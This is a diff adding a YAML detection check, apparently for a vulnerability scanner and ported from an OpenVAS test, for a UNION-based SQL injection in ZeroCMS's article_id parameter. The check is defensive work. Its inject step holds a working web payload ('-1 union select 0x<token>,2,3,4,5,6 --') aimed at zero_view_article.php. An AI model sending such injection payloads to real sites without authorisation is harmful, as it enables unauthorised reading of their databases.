@@ -1,0 +1,110 @@
+# ZeroCMS views/zero_view_article.php article_id UNION SQL injection (no CVE)
+#
+# The article_id parameter of views/zero_view_article.php is placed in an SQL query without sanitising, so a UNION SELECT
+# adds a row whose first column is printed in the article page.
+#
+# Detection (QoD 75), under the web root and /cms, /zerocms, /ZeroCMS:
+#   1. GET <dir>/index.php must be a ZeroCMS page (">zeroCMS<" and "Login").
+#   2. Control: article_id=1 must not contain the random token.
+#   3. article_id=-1 UNION SELECT 0x<hex of a random token>,2,3,4,5,6 must print the token in the page. The token only
+#      appears hex-encoded in the request, so a page that merely reflects the query string is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_zerocms_mul_sql_vuln_feb15.nasl (GPL-2.0-only). Improvements over the NVT:
+# random token instead of the fixed SQL-Injection-Test marker, and the control request.
+uid: 2bbfed2d-f665-4f9d-baf8-08c84e3afc29
+name: "ZeroCMS zero_view_article.php article_id SQL injection"
+description: |
+  Detects the UNION based SQL injection in the article_id parameter of views/zero_view_article.php of ZeroCMS.
+
+  The test checks that index.php is a ZeroCMS page, then requests the article view with a UNION SELECT whose first
+  column is a random token sent as a hexadecimal literal, and reports the finding when the page prints the token. A
+  control request with article_id=1 must not contain the token, and a page that only reflects the query string does
+  not show the decoded token. The test only reads data.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [zerocms, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "n" + rand_hex(6);
+      #{ tok: t, hex: hexstr(t) }
+    store_as: g
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/cms", "/zerocms", "/ZeroCMS"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: gate
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: gate
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/views/zero_view_article.php?article_id=1"
+    condition: 'gate.status == 200 && type_of(gate.body) == "string" && stridx(tolower(gate.body), ">zerocms<") >= 0 && stridx(gate.body, "Login") >= 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/views/zero_view_article.php?article_id=-1+union+select+0x{{g.hex}},2,3,4,5,6+--+"
+    condition: 'ctl.status > 0 && ctl.status < 500 && type_of(ctl.body) == "string" && stridx(ctl.body, g.tok) < 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: inj
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      inj.status == 200 && stridx(b, g.tok) >= 0
+    store_as: ok
+
+  - id: report
+    action: match
+    source: ok
+    pattern: "^true$"
+    condition: "ok == true"
+    on_match:
+      finding:
+        title: "ZeroCMS zero_view_article.php article_id SQL injection"
+        description: "The article_id parameter of views/zero_view_article.php of ZeroCMS reached an SQL statement unescaped: a UNION SELECT with a random token sent as a hexadecimal literal made the page print the token, while a plain article id did not."
+        remediation: "Update ZeroCMS to a release that fixes zero_view_article.php, or remove the application, and restrict access to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/views/zero_view_article.php?article_id=-1 UNION SELECT 0x<token>,... printed the token {{g.tok}} (the control with article_id=1 did not)"
+      stop: true
